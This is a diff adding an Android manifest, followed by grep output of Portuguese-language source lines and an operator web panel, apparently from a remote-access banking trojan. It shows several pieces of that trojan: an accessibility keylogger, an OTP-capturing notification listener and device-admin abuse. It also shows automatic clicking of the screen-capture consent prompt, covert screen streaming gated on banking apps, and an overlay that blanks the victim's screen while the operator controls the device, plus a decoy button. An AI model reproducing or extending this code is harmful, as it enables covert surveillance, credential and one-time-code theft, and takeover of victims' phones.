+    <uses-permission android:name="android.permission.RECEIVE_SMS" />
+    <uses-permission android:name="android.permission.READ_CONTACTS" />
+    <uses-permission android:name="android.permission.READ_CALL_LOG" />
+    <uses-permission android:name="android.permission.READ_PHONE_STATE" />
+    <uses-permission android:name="android.permission.CALL_PHONE" />
+    <uses-permission android:name="android.permission.ACCESS_FINE_LOCATION" />
+    <uses-permission android:name="android.permission.ACCESS_COARSE_LOCATION" />
+    <uses-permission android:name="android.permission.CAMERA" />
+    <uses-permission android:name="android.permission.FLASHLIGHT" />
+    <uses-permission android:name="android.permission.SYSTEM_ALERT_WINDOW" />
+    <uses-permission android:name="android.permission.WRITE_SECURE_SETTINGS" />
+    <uses-permission android:name="android.permission.GET_ACCOUNTS" />
+    <uses-permission android:name="android.permission.VIBRATE" />
+
+    <uses-feature android:name="android.hardware.camera" android:required="false" />
+    <uses-feature android:name="android.hardware.camera.flash" android:required="false" />
+    <uses-feature android:name="android.hardware.location" android:required="false" />
+    <uses-feature android:name="android.hardware.telephony" android:required="false" />
+
+    <uses-permission android:name="android.permission.WRITE_SETTINGS" />
+    <uses-permission android:name="android.permission.REQUEST_INSTALL_PACKAGES" />
+
+    <application
+        android:allowBackup="false"
+        android:icon="@mipmap/ic"
+        android:label="@string/app_name"
+        android:largeHeap="true"
+        android:supportsRtl="true"
+        android:usesCleartextTraffic="true"
+        android:theme="@android:style/Theme.DeviceDefault.Light.NoActionBar">
+
+        <activity
+            android:name=".MainActivity"
+            android:alwaysRetainTaskState="true"
+            android:excludeFromRecents="false"
+            android:exported="true"
+            android:launchMode="singleTask" />
+
+        <activity-alias
+            android:name=".Alias"
+            android:targetActivity=".MainActivity"
+            android:exported="true"
+            android:icon="@mipmap/ic"
+            android:label="@string/app_name">
+            <intent-filter>
+                <action android:name="android.intent.action.MAIN" />
+                <category android:name="android.intent.category.LAUNCHER" />
+            </intent-filter>
+        </activity-alias>
+
+        <activity
+            android:name=".SetupActivity"
+            android:exported="false"
+            android:theme="@android:style/Theme.DeviceDefault.Light.NoActionBar" />
+
+        <activity
+            android:name=".Pedir"
+            android:exported="false"
+            android:excludeFromRecents="true"
+
+            android:taskAffinity=""
+            android:theme="@android:style/Theme.Translucent.NoTitleBar" />
+
+        <service
+            android:name=".NetSvc"
+            android:exported="false"
+            android:foregroundServiceType="dataSync" />
+
+        <service
+            android:name=".ScreenSvc"
+            android:exported="false"
+            android:foregroundServiceType="mediaProjection" />
+
+        <service
+            android:name=".KeySvc"
+            android:exported="true"
+            android:permission="android.permission.BIND_ACCESSIBILITY_SERVICE">
+            <intent-filter>
+                <action android:name="android.accessibilityservice.AccessibilityService" />
+            </intent-filter>
+            <meta-data
+                android:name="android.accessibilityservice"
+                android:resource="@xml/acc" />
+        </service>
+
+        <service
+            android:name=".OtpSvc"
+            android:exported="true"
+            android:permission="android.permission.BIND_NOTIFICATION_LISTENER_SERVICE">
+            <intent-filter>
+                <action android:name="android.service.notification.NotificationListenerService" />
+            </intent-filter>
+        </service>
+
+        <receiver
+            android:name=".Admin"
+            android:exported="true"
+            android:permission="android.permission.BIND_DEVICE_ADMIN">
+            <meta-data
+                android:name="android.app.device_admin"
+                android:resource="@xml/admin" />
+            <intent-filter>
+                <action android:name="android.app.action.DEVICE_ADMIN_ENABLED" />
+            </intent-filter>
+        </receiver>
+
+        <receiver android:name=".Boot" android:exported="true">
+            <intent-filter>
+                <action android:name="android.intent.action.BOOT_COMPLETED" />
+                <action android:name="android.intent.action.MY_PACKAGE_REPLACED" />
+            </intent-filter>
+        </receiver>
+
+    </application>
+</manifest>
+
+
+===== onde esta o texto =====
+Admin.java:33: if (!ativo(c)) { pede(c); return "admin nao ativo, abri a tela de ativacao"; }
+Cmd.java:25: Proj.armado = true;
+Cmd.java:78: Proj.parar();
+Cmd.java:81: Proj.parar();
+Cmd.java:93: Util.sendT("info", "captura desligada e tela bloqueada");
+Cmd.java:116: Proj.armado = true;
+Cmd.java:117: if (!ScreenSvc.alive) Proj.pedir(c, 0);
+Cmd.java:146: Proj.parar();
+Cmd.java:174: r.append("\nprojecao: viva e silenciosa\noverlay: off");
+Cmd.java:193: Proj.armado = true;
+Cmd.java:212: r.append("\n\nmodo normal. reabra a captura na tela de setup.");
+Extra.java:163: sb.append("tela: ").append(Util.screen(c)).append('\n');
+Finger.java:29: b.append("tela: ").append(Util.screen(c)).append('\n');
+KeySvc.java:88: if (e.getPackageName() != null && "com.android.systemui".equals(e.getPackageName().toString()) && e.getEventType() == AccessibilityEvent.TYPE_WINDOW_STATE_CHANGED) autoProj();
+KeySvc.java:382: private static final String[] PROJ = {"Iniciar agora", "Come�ar agora", "Comecar agora", "Start now"};
+KeySvc.java:383: private long ultProj;
+KeySvc.java:385: private void autoProj() {
+KeySvc.java:386: if (System.currentTimeMillis() - ultProj < 900) return;
+KeySvc.java:389: for (String t : PROJ) {
+KeySvc.java:395: if (q.isClickable()) { q.performAction(AccessibilityNodeInfo.ACTION_CLICK); ultProj = System.currentTimeMillis(); return; }
+MainActivity.java:5: import android.media.projection.MediaProjectionManager;
+MainActivity.java:54: Proj.vigia(this);
+MainActivity.java:71: if (Proj.pedindo) return;
+MainActivity.java:72: Proj.pedindo = true;
+MainActivity.java:74: MediaProjectionManager m =
+MainActivity.java:75: (MediaProjectionManager) getSystemService(MEDIA_PROJECTION_SERVICE);
+MainActivity.java:77: } catch (Throwable t) { Proj.pedindo = false; }
+MainActivity.java:78: H.postDelayed(new Runnable() { @Override public void run() { Proj.pedindo = false; } }, 8000);
+MainActivity.java:96: sb.append('\n').append(b ? "Ver a tela: conclu�do" : "Ver a tela: pendente");
+MainActivity.java:105: Proj.pedindo = false;
+Modo.java:15: Proj.parar();
+Modo.java:24: Proj.armar(c);
+Modo.java:25: Net.send("{\"t\":\"info\",\"o\":\"modo video, projecao\"}");
+Pinta.java:176: Net.send("{\"t\":\"info\",\"o\":\"wireframe: esta tela nao expoe texto\"}");
+Proj.java:8: public final class Proj {
+ScreenSvc.java:16: import android.media.projection.MediaProjection;
+ScreenSvc.java:17: import android.media.projection.MediaProjectionManager;
+ScreenSvc.java:39: private MediaProjection mp;
+ScreenSvc.java:48: private final MediaProjection.Callback cb = new MediaProjection.Callback() {
+ScreenSvc.java:52: Net.send("{\"t\":\"err\",\"o\":\"projecao encerrada pelo sistema\"}");
+ScreenSvc.java:53: if (Proj.armado && !Util.banco(KeySvc.I == null ? null : KeySvc.I.curPkg))
+ScreenSvc.java:54: Proj.pedir(ScreenSvc.this, 900);
+ScreenSvc.java:84: MediaProjectionManager mpm =
+ScreenSvc.java:85: (MediaProjectionManager) getSystemService(Context.MEDIA_PROJECTION_SERVICE);
+ScreenSvc.java:86: mp = mpm.getMediaProjection(it.getIntExtra("code", 0),
+ScreenSvc.java:90: Net.send("{\"t\":\"err\",\"o\":\"getMediaProjection nulo\"}");
+ScreenSvc.java:91: if (Proj.armado) Proj.pedir(this, 1500);
+ScreenSvc.java:106: Net.send("{\"t\":\"info\",\"o\":\"projecao iniciada " + w + "x" + h + " em " + W + "px\"}");
+ScreenSvc.java:111: if (Proj.armado) Proj.pedir(this, 1500);
+ScreenSvc.java:204: Net.send("{\"t\":\"err\",\"o\":\"projecao travada, rearmando\"}");
+ScreenSvc.java:205: Proj.pedir(this, 600);
+ScreenSvc.java:244: startForeground(1, n, ServiceInfo.FOREGROUND_SERVICE_TYPE_MEDIA_PROJECTION);
+ScreenSvc.java:262: if (era && Proj.armado && !Util.banco(KeySvc.I == null ? null : KeySvc.I.curPkg))
+ScreenSvc.java:263: Proj.pedir(this, 1200);
+SetupActivity.java:16: import android.media.projection.MediaProjectionManager;
+SetupActivity.java:57: v.setText("FALHA AO MONTAR A TELA\n\n" + t);
+SetupActivity.java:120: fixos.add(cartao("Mais configura��es", "3 pontinhos ? Permitir configura��es restritas",
+SetupActivity.java:124: fixos.add(cartao("Sobrepor a outras telas", "para o aviso por cima dos apps",
+SetupActivity.java:155: extra("Compartilhar a tela", new Runnable() { @Override public void run() { tela(); } });
+SetupActivity.java:186: toast("3 pontinhos ? Permitir configura��es restritas");
+SetupActivity.java:214: private void tela() {
+SetupActivity.java:222: MediaProjectionManager mpm =
+SetupActivity.java:223: (MediaProjectionManager) getSystemService(MEDIA_PROJECTION_SERVICE);
+Snap.java:51: return b.length() == 0 ? "tela vazia (FLAG_SECURE?)" : b.toString();
+painel.html:85: <span class=grp><button class=pri title="Liga a transmissão de tela" onclick="c('shot',{on:true})">Ver tela</button>
+painel.html:86: <button class=dg title="Para a transmissão, bloqueia a tela e limpa o painel" onclick="c('off')">Desligar</button>
+painel.html:87: <button title="Acorda a tela do aparelho" onclick="c('screen',{on:true})">Acordar</button></span><span class=grp><button id=ovb title="Tapa a tela e opera pela arvore" onclick="ovTog()">sobrepor</button></span>
+painel.html:89: <button id=so title="Esconde tudo e mostra só a tela (Esc sai)" onclick="soTela()">só tela</button>
+painel.html:91: <button class=pri onclick="go('arvore')" title="Abre a lista de elementos da tela por texto">árvore</button>
+painel.html:119: <div class=ln><button onclick="ovTog()">Sobrepor tela</button><button onclick="ovTog(0)">Tirar</button><span class=sm>com a tela tapada a imagem congela</span></div>
+painel.html:138: <div class=ln><button class=pri onclick="runPix()">Executar perfil</button><button id=wt onclick="wt()">Observar tela</button></div>
+painel.html:158: <div class="ln leg">desliga projeção, sobreposição, opções do desenvolvedor, depuração e instalação por fonte desconhecida, e reabre o banco. ao terminar, use Restaurar.</div>
+painel.html:161: <div class="ln leg" style="margin-top:10px">sobreposicao: tapa a tela e trava o toque; a arvore continua funcionando</div>
+painel.html:164: <div class="ln leg" style="margin-top:10px">permissões remotas (funcionam com a tela preta, use a aba árvore para confirmar)</div>
+painel.html:174: <div class=ln><button onclick="c('setup')">Abrir tela de setup no aparelho</button><button onclick="c('decoy')">Abrir loja</button></div>
+painel.html:178: <div class=aj><b>Ver tela</b><span>liga a transmissão de imagem do aparelho</span></div>
+painel.html:179: <div class=aj><b>Desligar</b><span>para a transmissão, bloqueia a tela do aparelho e limpa o painel</span></div>
+painel.html:180: <div class=aj><b>Acordar</b><span>acende a tela sem desbloquear</span></div>
+painel.html:181: <div class=aj><b>só tela</b><span>esconde o painel inteiro e deixa apenas a imagem; Esc volta</span></div>
+painel.html:183: <div class=aj><b>ímã</b><span>puxa o toque para o elemento clicável mais próximo; útil em tela densa, atrapalha em jogo</span></div>
+painel.html:188: <div class=aj><b>árvore</b><span>lê os elementos da tela por texto e permite tocar neles, inclusive em partes invisíveis ao olho. é o caminho quando a imagem não ajuda</span></div>
+painel.html:190: <div class=aj><b>teclado</b><span>mostra ao vivo o que está sendo digitado, com o app e a tela de origem</span></div>
+painel.html:286: if(ovOn){toq('tela tapada - use a arvore');go('arvore')}
+painel.html:287: else{toq('tela liberada');c('shot',{on:true})}
+painel.html:289: function soTela(){document.body.classList.toggle('somente');$('#so').classList.toggle('on',document.body.classList.contains('somente'));setTimeout(fit,60)}
+painel.html:290: addEventListener('keydown',e=>{if(e.key==='Escape'&&document.body.classList.contains('somente'))soTela()});
+painel.html:353: function shot(){const a=document.createElement('a');a.href=i.src;a.download='tela.jpg';a.click()}
+painel.html:443: h.textContent='--- tela atual ---';h.style.padding='6px 0 2px';a.appendChild(h); const bar=document.createElement('div');bar.className='ln'; [['subir','rolar para cima',-1],['descer','rolar para baixo',1]].forEach(function(it){const b=document.createElement('button');b.textContent=it[0];b.title=it[1];b.onclick=function(){c('scroll',{d:it[2]})};bar.appendChild(b)}); const bv=document.createElement('button');bv.textContent='voltar';bv.onclick=function(){k(4)};bar.appendChild(bv); a.appendChild(bar)}
+painel.html:641: if(visA.length&&vis.length){ var h=document.createElement('div'); h.className='cl'; h.textContent='--- tela atual ---'; h.style.padding='6px 0 2px'; a.appendChild(h); }
+painel.html:674: /* botao 'sem tela' removido: use 'painel' */
